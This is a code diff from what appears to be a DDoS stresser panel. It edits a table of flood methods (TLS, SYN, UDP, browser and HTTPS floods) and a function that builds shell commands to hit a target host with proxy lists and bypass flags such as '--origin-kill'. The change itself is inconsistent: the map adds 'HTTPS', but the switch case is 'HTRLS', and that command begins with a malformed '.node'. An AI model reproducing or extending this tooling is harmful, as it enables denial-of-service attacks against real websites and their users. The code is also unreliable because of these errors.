@@ -16,7 +16,7 @@ const methods = {
   TLSV3: 'tlsv3.js',
   TLSV4: 'tlsv4.js',
   FLOODV2: 'm-flood.js',
-  SPACE: 'flh',
+  HTTPS: 'https.js',
   SCRAPE: 'sc.js',
   BROWSER: 'browser.js',
   UDPGBPS: 'new',
@@ -40,7 +40,7 @@ function generateCommand(method, host, time, port) {
     case 'FLOODV2':   return `node m-flood.js ${host} ${time} 32 4 proxy.txt --full`;
     case 'TCPSYN':    return `./coli ${host} ${port} 16 ${time}`;
     case 'TLSV2':     return `node tlsv2.js ${host} ${time} 64 4 proxy.txt`;
-    case 'SPACE':     return `./flh ${host} ${time} 32 4 proxy.txt --origin-kill`;
+    case 'HTRLS':     return `.node https.js ${host} ${time} 32 4 proxy.txt --bfm true --cache true`;
     case 'SCRAPE':    return `node sc.js`;
     case 'UDPGBPS':   return `./new ${host} ${port} ${time} 32 --bw`;
     case 'BROWSER':   return `node browser.js ${host} ${time} 2 1 3`;
